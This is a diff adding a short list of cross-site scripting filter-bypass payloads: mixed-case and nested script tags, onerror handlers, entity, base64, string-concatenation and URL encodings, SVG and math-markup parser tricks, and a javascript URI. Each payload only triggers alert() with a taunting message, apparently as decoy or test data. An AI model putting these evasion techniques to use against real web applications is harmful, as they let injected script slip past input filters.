@@ -1,0 +1,12 @@
+<ScRiPt>alert('YoU bYpAsSeD tHe FiLtEr BuT nOt ReAlItY')</sCrIpT>
+<scr<script>ipt>alert('Nested tags? Nested disappointment.')</scr</script>ipt>
+<img src=x onerror=alert`Still not gonna work even with template literals`>
+<img src=x onerror="&#97;&#108;&#101;&#114;&#116;&#40;'HTML entities cant save you'&#41;">
+<img src=x onerror=eval(atob('YWxlcnQoJ05pY2UgYmFzZTY0LiBTdGlsbCBmYWtlLicp'))>
+<img src=x onerror=top['al'+'ert']('String concat bypass? More like string concat bye.')>
+<img src=x onerror=window['alert']('Window.alert? More like window.fail.')>
+%3Cscript%3Ealert('URL encoding wont help you here')%3C/script%3E
+%253Cscript%253Ealert('Double encoding? Double fake.')%253C%252Fscript%253E
+<svg><script>alert&#40;'XML encoding in SVG. Very sophisticated. Very fake.'&#41;</script>
+<math><mtext><table><mglyph><style><!--</style><img src=x onerror="alert('You built a whole HTML parser bypass for THIS?')">
+<a href="javas&#99;ript:alert('Entity-encoded javascript URI. I admire the effort.')">click</a>
